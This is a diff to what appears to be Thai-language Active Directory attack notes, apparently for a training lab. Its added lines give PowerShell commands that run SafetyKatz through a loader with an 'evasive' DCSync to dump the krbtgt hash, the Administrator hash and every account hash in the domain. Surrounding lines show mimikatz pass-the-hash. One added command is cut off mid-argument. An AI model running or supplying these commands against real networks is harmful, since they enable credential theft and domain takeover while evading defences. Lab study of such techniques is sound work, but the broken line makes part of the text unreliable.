@@ -49,6 +49,20 @@ mimikatz # sekurlsa::pth /user:svc_backup /domain:corp.local /ntlm:<hash> /run:p
 SafetyKatz.exe "lsadump::dcsync /user:dcorp\krbtgt" "exit"
 ```
 
+**ดึง krbtgt** (เป้าหมักหลัก):
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /user:dcorp\krbtgt" "exit"
+```
+
+**ดึง Administrator** (เอาไว้ใช้ PTH):
+```powershell  
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsy
+```
+
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:dollarcorp.moneycorp.local /all /csv" "exit"
+```
+
 ---
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
 
